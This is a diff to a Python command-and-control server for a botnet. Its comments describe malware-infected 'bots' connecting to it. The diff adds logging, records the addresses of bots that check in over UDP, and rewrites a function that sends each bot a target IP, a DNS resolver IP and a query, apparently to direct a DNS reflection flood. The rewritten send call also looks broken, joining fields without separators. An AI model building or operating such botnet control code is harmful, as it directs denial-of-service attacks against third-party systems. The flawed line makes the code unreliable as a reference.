@@ -5,6 +5,7 @@ The "bots" which are infected with the malware will also connect to this server 
 
 import socket
 import threading
+import logging
 
 class Server:
     
@@ -62,15 +63,18 @@ class Server:
 
     def botnetConn(self):
         print("botnetConn started")
+        logging.basicConfig(level=logging.INFO)
+        logging.info(
+            "botnetConn started"
+        )
         self.botnet_socket = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
         self.botnet_socket.bind((self.host, self.bot_port))
         while True:
             msg, bot_adr = self.botnet_socket.recvfrom(1024)
             self.botnets.append(bot_adr)
-            print(bot_adr)
+            logging.info(f"{bot_adr}")
 
     def send_to_bots(self):
-        s = self.botnet_socket
         for adr in self.botnets:
-            s.sendto(adr, f"{self.target_IP}\n{self.resolver_IP}\n{self.query}\n".encode())
+            self.botnet_socket.sendto(self.target_IP + self.resolver_IP + self.query, adr)
 
